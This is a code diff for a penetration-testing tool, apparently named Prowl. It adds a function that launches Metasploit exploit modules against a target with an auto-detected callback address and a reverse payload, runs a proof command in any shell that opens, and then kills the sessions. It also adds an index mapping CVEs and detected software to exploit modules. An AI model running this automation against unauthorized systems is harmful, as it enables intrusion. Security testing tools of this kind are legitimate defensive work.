@@ -389,6 +389,94 @@ def msf_check(module, host, port, timeout=200):
     return {"verdict": verdict, "output": out.strip()}
 
 
+def _detect_lhost(target_host):
+    """Best-effort local IP the target would reach us on: open a UDP socket toward the
+    target and read back the local address the OS would use. No packet is actually sent,
+    so it is silent. Returns the IP string, or None if it cannot be determined."""
+    if not target_host:
+        return None
+    try:
+        import socket
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect((target_host, 9))
+            return s.getsockname()[0]
+        finally:
+            s.close()
+    except Exception:
+        return None
+
+
+_MSF_SESSION_RE = re.compile(r"session \d+ opened", re.I)
+
+
+def msf_exploit(module, host, port, lhost, lport=4444, proof_cmd="id", payload=None, timeout=360):
+    """Launch an exploit module for real against the authorized target. Fires the module
+    with an auto-detected LHOST and a reverse payload, waits for a session, runs one proof
+    command in it, then kills every session so none dangles after the call. Returns
+    {opened, output} or None when the brick is dormant. This is the loudest thing Prowl does."""
+    if not msf_enabled() or not module or not host or not lhost:
+        return None
+    cmds = [f"use {module}", f"set RHOSTS {host}"]
+    if port:
+        cmds.append(f"set RPORT {port}")
+    cmds += [f"set LHOST {lhost}", f"set LPORT {lport}", "set ExitOnSession false"]
+    if payload:
+        cmds.append(f"set PAYLOAD {payload}")
+    # run -z fires the exploit and backgrounds any session instead of dropping into it.
+    cmds.append("run -z")
+    cmds.append(f"sessions -C {proof_cmd}")   # run the proof command on any shell that opened
+    cmds.append("sessions -K")                # kill all sessions so nothing lingers
+    out = _msf_run_console(cmds, timeout=timeout) or ""
+    low = out.lower()
+    opened = bool(_MSF_SESSION_RE.search(out)) or "command shell session" in low or "meterpreter session" in low
+    return {"opened": opened, "output": out.strip()}
+
+
+# ---- exploitation correlation index (finding -> Metasploit module) ----
+# A small, versioned catalog that maps a finding straight to its module, keyed by CVE and
+# by detected technology, so Prowl does not have to live-search Metasploit every time and
+# can map a service or component to a module even when a live search is slow or offline.
+
+_EXPLOIT_INDEX = None
+
+
+def _load_exploit_index():
+    global _EXPLOIT_INDEX
+    if _EXPLOIT_INDEX is None:
+        try:
+            p = os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))),
+                             "catalog", "exploits.json")
+            with open(p, encoding="utf-8") as f:
+                _EXPLOIT_INDEX = json.load(f)
+        except Exception:
+            _EXPLOIT_INDEX = {}
+    return _EXPLOIT_INDEX
+
+
+def modules_for_cve(cve):
+    """Metasploit modules the index maps to this CVE, or []."""
+    if not cve:
+        return []
+    return list(_load_exploit_index().get("by_cve", {}).get(cve.upper(), []))
+
+
+def modules_for_tech(product, version=""):
+    """Metasploit modules the index maps to a detected technology. A version key of "*"
+    matches any version; otherwise the detected version must start with the key."""
+    if not product:
+        return []
+    entry = _load_exploit_index().get("by_tech", {}).get(str(product).lower())
+    if not entry:
+        return []
+    mods = []
+    for vkey, mlist in entry.items():
+        if vkey == "*" or (version and str(version).startswith(vkey)):
+            for m in mlist:
+                if m not in mods:
+                    mods.append(m)
+    return mods
+
 
 # ---- feroxbuster (recursive content discovery) and arjun (hidden parameters) ----
 # These power the "noisy" discovery tier: they actively brute-force paths and
